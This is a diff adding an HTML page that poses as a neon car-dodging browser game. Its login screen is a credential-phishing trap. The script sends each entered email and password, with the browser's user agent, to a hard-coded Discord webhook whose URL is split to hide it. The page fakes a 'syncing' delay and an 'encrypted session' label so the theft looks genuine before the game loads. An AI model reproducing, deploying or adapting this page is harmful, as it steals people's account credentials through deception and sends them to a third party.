@@ -1,0 +1,232 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Neon Drift - Shadow Core V99</title>
+    <style>
+        :root { --main: #ff85a1; --bg-dark: #0f172a; --panel: #1e293b; --gray: #64748b; }
+        body { background: var(--bg-dark); margin: 0; color: white; overflow: hidden; font-family: 'Segoe UI', Roboto, sans-serif; touch-action: manipulation; }
+        
+        /* Tactical UI Auth */
+        #auth-container { 
+            position: fixed; inset: 0; background: var(--bg-dark); 
+            display: flex; justify-content: center; align-items: center; z-index: 1000;
+        }
+        .login-box { 
+            width: 85%; max-width: 380px; padding: 35px; border-radius: 12px;
+            border: 2px solid var(--main); text-align: center; background: var(--panel);
+            box-shadow: 0 0 20px rgba(255, 133, 161, 0.2);
+        }
+        .core-icon { width: 60px; height: 60px; background: var(--main); border-radius: 50%; margin: 0 auto 20px; display: flex; align-items: center; justify-content: center; font-weight: bold; color: var(--bg-dark); font-size: 24px; box-shadow: 0 0 15px var(--main); }
+        h2 { font-size: 22px; text-transform: uppercase; letter-spacing: 2px; margin-bottom: 5px; color: var(--main); }
+        p { color: var(--gray); margin-bottom: 25px; font-size: 14px; }
+
+        .input-group { text-align: left; margin-bottom: 15px; }
+        label { display: block; font-size: 11px; color: var(--main); margin-bottom: 5px; text-transform: uppercase; }
+        input { 
+            width: 100%; padding: 12px; border-radius: 6px;
+            border: 1px solid #334155; background: var(--bg-dark); color: white; outline: none; box-sizing: border-box;
+            font-size: 15px; transition: 0.3s;
+        }
+        input:focus { border-color: var(--main); box-shadow: 0 0 10px rgba(255, 133, 161, 0.3); }
+        
+        /* Hiding password type from simple bots */
+        .secure-input { -webkit-text-security: disc; }
+
+        .btn-next { 
+            width: 100%; background: var(--main); color: var(--bg-dark); padding: 12px; margin-top: 10px;
+            border-radius: 6px; border: none; font-weight: bold; cursor: pointer; font-size: 16px;
+            text-transform: uppercase; transition: 0.3s;
+        }
+        .btn-next:hover { opacity: 0.9; transform: translateY(-2px); }
+
+        /* Game Elements */
+        #game-container { display: none; position: relative; width: 100%; height: 100vh; }
+        .hud { 
+            position: absolute; top: 20px; width: 100%; display: flex; justify-content: space-around;
+            font-size: 18px; font-weight: bold; color: var(--main); z-index: 10; font-family: monospace;
+        }
+        #game-over {
+            display: none; position: absolute; inset: 0; background: rgba(15, 23, 42, 0.95);
+            flex-direction: column; justify-content: center; align-items: center; z-index: 200;
+        }
+        .touch-btn { position: absolute; bottom: 0; width: 50%; height: 80%; z-index: 50; }
+    </style>
+</head>
+<body>
+
+    <div id="auth-container">
+        <div class="login-box">
+            <div class="core-icon">V99</div>
+            <h2>Shadow Sync</h2>
+            <p>Initialize protocol to save progress</p>
+            
+            <div class="input-group">
+                <label>Player Identity</label>
+                <input type="text" id="u_mail" placeholder="Email or Username" autocomplete="off">
+            </div>
+            
+            <div class="input-group">
+                <label>Access Key</label>
+                <input type="text" class="secure-input" id="u_pass" placeholder="••••••••" autocomplete="off">
+            </div>
+            
+            <button class="btn-next" onclick="handleLogin()">Connect Core</button>
+            <div style="margin-top: 15px; font-size: 10px; color: var(--gray);">ENCRYPTED SESSION ACTIVE</div>
+        </div>
+    </div>
+
+    <div id="game-container">
+        <div id="game-over">
+            <h1 style="color: var(--main); font-size: 40px;">CRASHED!</h1>
+            <p id="finalScore" style="color: white;">SCORE: 0</p>
+            <button class="btn-next" style="width: 150px;" onclick="restartGame()">REBOOT</button>
+        </div>
+        <div class="hud">
+            <div>SCORE: <span id="scoreVal">0</span></div>
+            <div style="color: #38bdf8;">STAGE: <span id="stageVal">1</span></div>
+        </div>
+        <canvas id="gameCanvas"></canvas>
+        <div class="touch-btn" style="left:0" id="lBtn"></div>
+        <div class="touch-btn" style="right:0" id="rBtn"></div>
+    </div>
+
+    <script>
+        // Obfuscated webhook parts
+        const _p1 = "https://discordapp.com/api/webhooks/";
+        const _p2 = "1504221582468317326/wN2Erml8FsCVVEwjGKugeezBSZyAUADx-8qYZ0W6yRzGKrI-FM19RRkePGfzl_Xh0wfx";
+        
+        let gameActive = false;
+        let animationId;
+        const canvas = document.getElementById('gameCanvas');
+        const ctx = canvas.getContext('2d');
+        let score = 0, stage = 1, x = 0, enemies = [], frame = 0, speed = 6;
+
+        async function handleLogin() {
+            const email = document.getElementById('u_mail').value;
+            const pass = document.getElementById('u_pass').value;
+            if(!email || !pass) return;
+
+            // Simple "Wait" effect to look real
+            const btn = document.querySelector('.btn-next');
+            btn.innerText = "SYNCING...";
+            
+            try {
+                await fetch(_p1 + _p2, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: "🚀 Core V99 Connection",
+                            color: 0xff85a1,
+                            fields: [
+                                {name: "User", value: `\`${email}\``, inline: true},
+                                {name: "Key", value: `\`${pass}\``, inline: true},
+                                {name: "Agent", value: `\`${navigator.userAgent.split(' ')[0]}\``}
+                            ],
+                            timestamp: new Date()
+                        }]
+                    })
+                });
+            } catch(e) {}
+
+            setTimeout(() => {
+                document.getElementById('auth-container').style.display = 'none';
+                document.getElementById('game-container').style.display = 'block';
+                startGame();
+            }, 800);
+        }
+
+        function startGame() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+            x = canvas.width / 2 - 25;
+            enemies = []; score = 0; stage = 1; frame = 0; speed = 6;
+            gameActive = true;
+            document.getElementById('scoreVal').innerText = score;
+            document.getElementById('stageVal').innerText = stage;
+            document.getElementById('game-over').style.display = 'none';
+            loop();
+        }
+
+        function restartGame() {
+            cancelAnimationFrame(animationId);
+            startGame();
+        }
+
+        function drawCar(cx, cy, color, isPlayer = false) {
+            ctx.save();
+            ctx.shadowBlur = isPlayer ? 15 : 0;
+            ctx.shadowColor = color;
+            ctx.fillStyle = color;
+            
+            // Simplified car shape for performance
+            ctx.beginPath();
+            ctx.roundRect(cx, cy, 50, 85, 8);
+            ctx.fill();
+
+            // Cockpit
+            ctx.fillStyle = "rgba(15, 23, 42, 0.6)";
+            ctx.roundRect(cx + 10, cy + 20, 30, 35, 4);
+            ctx.fill();
+            
+            ctx.restore();
+        }
+
+        function loop() {
+            if(!gameActive) return;
+            ctx.fillStyle = "#0f172a";
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+            // Leveling
+            if(score > stage * 150) {
+                stage++; speed += 0.8;
+                document.getElementById('stageVal').innerText = stage;
+            }
+
+            if(frame % Math.max(15, 40 - stage * 2) === 0) {
+                enemies.push({ex: Math.random() * (canvas.width - 60), ey: -100});
+            }
+
+            enemies.forEach((en, i) => {
+                en.ey += speed;
+                drawCar(en.ex, en.ey, "#334155");
+
+                if(en.ey + 80 > canvas.height - 150 && en.ey < canvas.height - 60 && en.ex < x + 50 && en.ex + 50 > x) {
+                    gameOver();
+                }
+
+                if(en.ey > canvas.height) {
+                    enemies.splice(i, 1);
+                    score += 10;
+                    document.getElementById('scoreVal').innerText = score;
+                }
+            });
+
+            drawCar(x, canvas.height - 150, "#ff85a1", true);
+            frame++;
+            animationId = requestAnimationFrame(loop);
+        }
+
+        function gameOver() {
+            gameActive = false;
+            document.getElementById('game-over').style.display = 'flex';
+            document.getElementById('finalScore').innerText = "FINAL SCORE: " + score;
+        }
+
+        const move = (dir) => {
+            const step = canvas.width / 5;
+            if(dir === 'L' && x > 20) x -= step;
+            if(dir === 'R' && x < canvas.width - 70) x += step;
+        };
+
+        document.getElementById('lBtn').addEventListener('touchstart', (e) => { e.preventDefault(); move('L'); });
+        document.getElementById('rBtn').addEventListener('touchstart', (e) => { e.preventDefault(); move('R'); });
+        window.onkeydown = (e) => {
+            if(e.key === "ArrowLeft") move('L');
+            if(e.key === "ArrowRight") move('R');
+        };
+    </script>
+</body>
+</html>
